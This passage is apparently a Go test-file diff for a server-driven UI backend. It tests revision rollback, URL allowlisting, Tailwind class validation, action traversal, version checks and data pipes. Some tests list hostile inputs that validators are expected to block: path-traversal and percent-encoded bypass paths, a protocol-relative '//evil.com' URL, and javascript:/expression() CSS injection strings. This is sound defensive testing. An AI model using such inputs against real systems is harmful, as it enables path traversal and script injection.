+		t.Fatalf("发布草稿 v2 失败: %v", err)
+	}
+	if strings.TrimSpace(publishedV2.DataSources) != dsV2 {
+		t.Fatalf("发布 v2 后 data_sources 丢失: got=%s want=%s", publishedV2.DataSources, dsV2)
+	}
+
+	// 5. 回滚至 v1，校验线上页面与回滚返回值均恢复为 dsV1
+	rolledBack, err := sdui.RollbackPageRevision(appID, pageID, 1)
+	if err != nil {
+		t.Fatalf("回滚至 v1 失败: %v", err)
+	}
+	if strings.TrimSpace(rolledBack.DataSources) != dsV1 {
+		t.Fatalf("回滚至 v1 后 data_sources 丢失: got=%s want=%s", rolledBack.DataSources, dsV1)
+	}
+	var reloaded models.DynamicPage
+	if err := db.DB.Where("app_id = ? AND page_id = ?", appID, pageID).First(&reloaded).Error; err != nil {
+		t.Fatalf("重查线上页面失败: %v", err)
+	}
+	if strings.TrimSpace(reloaded.DataSources) != dsV1 {
+		t.Fatalf("数据库内回滚后 data_sources 丢失: got=%s want=%s", reloaded.DataSources, dsV1)
+	}
+}
+
+// TestProtocolRelativeURLPathTraversalBlocked 验证 isAllowedReleaseRelativeURL 阻断路径穿越与编码绕过。
+func TestProtocolRelativeURLPathTraversalBlocked(t *testing.T) {
+	blocked := []string{
+		"/api/v1/articles/../admin/pages",
+		"/api/v1/articles/%2e%2e/admin/pages",
+		"/api/v1/articles/%2E%2E/admin/pages",
+		"/api/v1/articles/%2fadmin/pages",
+		"/api/v1/articles\\..\\admin",
+		"/api/v1/articles/%5cadmin",
+		"//evil.com/api/v1/articles",
+	}
+	for _, raw := range blocked {
+		if isAllowedReleaseRelativeURL(raw) {
+			t.Fatalf("危险路径 %q 必须被 isAllowedReleaseRelativeURL 拦截", raw)
+		}
+	}
+	if !isAllowedReleaseRelativeURL("/api/v1/articles?id=123") {
+		t.Fatal("合法同源白名单路径应当放行")
+	}
+}
+
+// TestValidateTWStringBlocksInjections 验证 SDUI 2.0 ValidateTWString 拦截非法注入。
+func TestValidateTWStringBlocksInjections(t *testing.T) {
+	cases := []string{
+		"bg-[url(javascript:alert(1))]",
+		"text-[expression(1)]",
+	}
+	for _, tw := range cases {
+		if err := ValidateTWString(tw); err == nil {
+			t.Fatalf("非法 TW %q 必须被 ValidateTWString 拦截", tw)
+		}
+	}
+	if err := ValidateTWString("flex flex-col p-[24rpx] rounded-[20rpx] bg-[#ffffff]"); err != nil {
+		t.Fatalf("合法 TW 不应被拦截: %v", err)
+	}
+}
+
+// TestSDUIDataSourcesCapabilityAndWalkActions 验证 DataSources 纳入 upstream 能力依赖及 WalkActions 全树遍历。
+func TestSDUIDataSourcesCapabilityAndWalkActions(t *testing.T) {
+	blocks := []models.BlockItem{
+		{
+			ID:   "card_1",
+			Type: "custom",
+			Props: map[string]interface{}{
+				"purchase_action": map[string]interface{}{
+					"type": "request_payment",
+					"payload": map[string]interface{}{
+						"sku": "vip_month",
+						"on_complete": []interface{}{
+							map[string]interface{}{
+								"type":    "toast",
+								"payload": map[string]interface{}{"text": "完成"},
+							},
+						},
+					},
+				},
+			},
+		},
+	}
+
+	seen := map[string]bool{}
+	if err := WalkActions(blocks, func(a *models.BlockAction) error {
+		seen[a.Type] = true
+		return nil
+	}); err != nil {
+		t.Fatalf("WalkActions 遍历失败: %v", err)
+	}
+	if !seen["request_payment"] || !seen["toast"] {
+		t.Fatalf("WalkActions 必须遍历 Props 内嵌动作及 payload.on_complete，实际: %#v", seen)
+	}
+
+	// 验证非空 DataSources 纳入 upstream 能力依赖
+	matrix := map[string]models.CapabilityMatrixEntry{
+		"payment":  {State: "enabled"},
+		"upstream": {State: "disabled"},
+	}
+	report := ValidatePageCapabilitiesForMatrix(blocks, matrix, true, `[{"key":"list","upstream":"gtt","path":"/api/list"}]`)
+	if report.IsValid {
+		t.Fatal("存在非空 DataSources 且 upstream 能力未启用时应阻断发布")
+	}
+}
+
+// TestMCPAdminExecuteConfirmedPassthrough 验证 sdui.admin.execute 将顶层 confirmed 写入 payload["confirmed"]。
+func TestMCPAdminExecuteConfirmedPassthrough(t *testing.T) {
+	server := NewMCPService()
+	payload := map[string]interface{}{"app_id": "wx_test_confirmed"}
+	// 传入未知写操作：在 ExecuteAdminMCPOperationWithTenant 中不会因缺少 payload["confirmed"] 被拦截，而是进入操作分发
+	_, err := server.ExecuteToolWithContext("admin_tester", "wx_test_confirmed", []string{"release"}, "sdui.admin.execute", map[string]interface{}{
+		"app_id":    "wx_test_confirmed",
+		"operation": "unknown.write.op",
+		"confirmed": true,
+		"payload":   payload,
+	})
+	if err == nil {
+		t.Fatal("未知操作应返回错误")
+	}
+	if strings.Contains(err.Error(), "confirmed") {
+		t.Fatalf("顶层 confirmed=true 应已透传至 payload，不应再报 confirmed 错误: %v", err)
+	}
+	if got, ok := payload["confirmed"].(bool); !ok || !got {
+		t.Fatalf("payload[\"confirmed\"] 应为 true，实际: %#v", payload["confirmed"])
+	}
+}
+
+// TestSDUIVersionSupport 验证 X-SDUI-Version 白名单仅放行空值与 2.0，拦截 1.1 及其他非法版本。
+func TestSDUIVersionSupport(t *testing.T) {
+	for _, v := range []string{"", "2.0", " 2.0 "} {
+		if !IsSupportedSDUIVersion(v) {
+			t.Fatalf("版本 %q 应受支持", v)
+		}
+	}
+	for _, v := range []string{"0.9", "1.0", "1.1", "2.1", "3.0"} {
+		if IsSupportedSDUIVersion(v) {
+			t.Fatalf("非法版本 %q 应被拒绝", v)
+		}
+	}
+}
+
+// TestSDUIMaintenancePagePrimitives 验证维护页仅使用纯 SDUI 2.0 原语（view / text / button）。
+func TestSDUIMaintenancePagePrimitives(t *testing.T) {
+	page := buildMaintenancePage("wx_test_maint")
+	var blocks []models.BlockItem
+	if err := json.Unmarshal([]byte(page.Blocks), &blocks); err != nil {
+		t.Fatalf("解析维护页积木失败: %v", err)
+	}
+	allowed := map[string]bool{"view": true, "text": true, "button": true}
+	if err := WalkBlocks(blocks, func(b *models.BlockItem) error {
+		if !allowed[b.Type] {
+			t.Fatalf("维护页包含非 SDUI 2.0 原语积木: %s", b.Type)
+		}
+		return nil
+	}); err != nil {
+		t.Fatalf("遍历维护页积木失败: %v", err)
+	}
+}
+
+// TestProtocolValidatorNestedNativeActionsAndUploadFile 验证嵌套块原生动作校验与 upload_file 同源相对 url 放行。
+func TestProtocolValidatorNestedNativeActionsAndUploadFile(t *testing.T) {
+	blocks := []models.BlockItem{
+		{
+			ID:   "wrap",
+			Type: "view",
+			Children: []models.BlockItem{
+				{ID: "loc", Type: "button", Props: map[string]interface{}{"label": "定位"}, Action: &models.BlockAction{Type: "open_location", Payload: map[string]interface{}{}}},
+				{ID: "save", Type: "button", Props: map[string]interface{}{"label": "保存"}, Action: &models.BlockAction{Type: "save_image", Payload: map[string]interface{}{}}},
+				{ID: "cs", Type: "button", Props: map[string]interface{}{"label": "客服"}, Action: &models.BlockAction{Type: "open_customer_service", Payload: map[string]interface{}{"url": "http://insecure.example.com"}}},
+			},
+		},
+	}
+	rawBlocks, _ := json.Marshal(blocks)
+	report := ValidateDynamicPage(&models.DynamicPage{
+		AppID: "wx_test", PageID: "p1", Title: "测试", BusinessType: "custom", Blocks: string(rawBlocks),
+	})
+	if report.IsValid {
+		t.Fatal("嵌套块中的非法 open_location / save_image / open_customer_service 应校验失败")
+	}
+
+	uploadBlocks := []models.BlockItem{
+		{
+			ID:     "up",
+			Type:   "button",
+			Props:  map[string]interface{}{"label": "上传"},
+			Action: &models.BlockAction{Type: "upload_file", Payload: map[string]interface{}{"file_path": "/tmp/a.png", "url": "/api/v1/media/upload"}},
+		},
+	}
+	rawUpload, _ := json.Marshal(uploadBlocks)
+	uploadReport := ValidateDynamicPage(&models.DynamicPage{
+		AppID: "wx_test", PageID: "p2", Title: "上传", BusinessType: "custom", Blocks: string(rawUpload),
+	})
+	if !uploadReport.IsValid {
+		t.Fatalf("upload_file 携带合法同源相对 url 应校验通过，实际错误: %v", uploadReport.Errors)
+	}
+}
+
+// TestPipeNewTwelvePipes 验证 expr_pipes 新增 12 个受控管道与前端同构。
+func TestPipeNewTwelvePipes(t *testing.T) {
+	if got := ApplyPipe(1234.5, "format_currency"); got != "¥1,234.50" {
+		t.Fatalf("format_currency 异常: %v", got)
+	}
+	if got := ApplyPipe("2026-12-01 10:00:00", "relative_time:2026-12-01 10:05:00"); got != "5分钟前" {
+		t.Fatalf("relative_time 异常: %v", got)
+	}
+	if got := ApplyPipe("13812345678", "mask_phone"); got != "138****5678" {
+		t.Fatalf("mask_phone 异常: %v", got)
+	}
+	if got := ApplyPipe("  hi  ", "trim"); got != "hi" {
+		t.Fatalf("trim 异常: %v", got)
+	}
+	if got := ApplyPipe("abc", "upper"); got != "ABC" {
+		t.Fatalf("upper 异常: %v", got)
+	}
+	if got := ApplyPipe("ABC", "lower"); got != "abc" {
+		t.Fatalf("lower 异常: %v", got)
+	}
+	if got := ApplyPipe("a-b-c", "replace:-,_"); got != "a_b_c" {
+		t.Fatalf("replace 异常: %v", got)
+	}
+	if got := ApplyPipe(10, "add:5"); got != float64(15) {
+		t.Fatalf("add 异常: %v", got)
+	}
+	if got := ApplyPipe(10, "sub:3"); got != float64(7) {
+		t.Fatalf("sub 异常: %v", got)
+	}
+	if got := ApplyPipe(4, "mul:2.5"); got != float64(10) {
+		t.Fatalf("mul 异常: %v", got)
+	}
+	if got := ApplyPipe(10, "div:4"); got != float64(2.5) {
+		t.Fatalf("div 异常: %v", got)
+	}
+	if got := ApplyPipe(10, "div:0"); got != float64(0) {
+		t.Fatalf("div 除零保护异常: %v", got)
+	}
+	items := []interface{}{
+		map[string]interface{}{"name": "b", "score": 20},
+		map[string]interface{}{"name": "a", "score": 50},
+	}
+	sorted, ok := ApplyPipe(items, "sort_by:score,desc").([]interface{})
+	if !ok || len(sorted) != 2 || sorted[0].(map[string]interface{})["name"] != "a" {
+		t.Fatalf("sort_by 异常: %#v", sorted)
+	}
+}
+
+// TestValidationConditionNewSixOperators 验证 EvaluateCondition 新增 6 个受控条件操作符。
+func TestValidationConditionNewSixOperators(t *testing.T) {
+	ctx := map[string]interface{}{
+		"state": map[string]interface{}{
+			"title": "hello_world",
+			"tags":  []interface{}{"go", "sdui"},
+			"empty": "",
+		},
+	}
+	if !EvaluateCondition(map[string]interface{}{"path": "$state.title", "contains": "world"}, ctx) {
+		t.Fatal("contains 字符串匹配失败")
+	}
+	if !EvaluateCondition(map[string]interface{}{"path": "$state.tags", "contains": "sdui"}, ctx) {
+		t.Fatal("contains 数组匹配失败")
+	}
+	if !EvaluateCondition(map[string]interface{}{"path": "$state.title", "starts_with": "hello"}, ctx) {
+		t.Fatal("starts_with 匹配失败")
+	}
+	if !EvaluateCondition(map[string]interface{}{"path": "$state.title", "ends_with": "world"}, ctx) {
+		t.Fatal("ends_with 匹配失败")
+	}
+	if !EvaluateCondition(map[string]interface{}{"path": "$state.empty", "empty": true}, ctx) {
+		t.Fatal("empty 匹配失败")
+	}
+	if !EvaluateCondition(map[string]interface{}{"path": "$state.tags", "length_gt": 1}, ctx) {
+		t.Fatal("length_gt 匹配失败")
+	}
+	if !EvaluateCondition(map[string]interface{}{"path": "$state.tags", "length_lte": 2}, ctx) {
+		t.Fatal("length_lte 匹配失败")
+	}
+}
+
+// TestMCPContractsActionAlignment 验证 update_list_item / remove_list_item / storage_get 契约参数名对齐 action.ts。
+func TestMCPContractsActionAlignment(t *testing.T) {
+	actions := mcpActionContracts()
+	checkPayload := func(name string, wantContains string) {
+		entry, ok := actions[name].(map[string]interface{})
+		if !ok {
+			t.Fatalf("缺少动作契约 %s", name)
+		}
+		payload, _ := entry["payload"].([]string)
+		joined := strings.Join(payload, ",")
+		if !strings.Contains(joined, wantContains) {
+			t.Fatalf("动作 %s 参数契约应包含 %q，实际: %v", name, wantContains, payload)
+		}
+	}
+	checkPayload("update_list_item", "match_field")
+	checkPayload("update_list_item", "patch")
+	checkPayload("remove_list_item", "match_field")
+	checkPayload("storage_get", "save_as")
 }
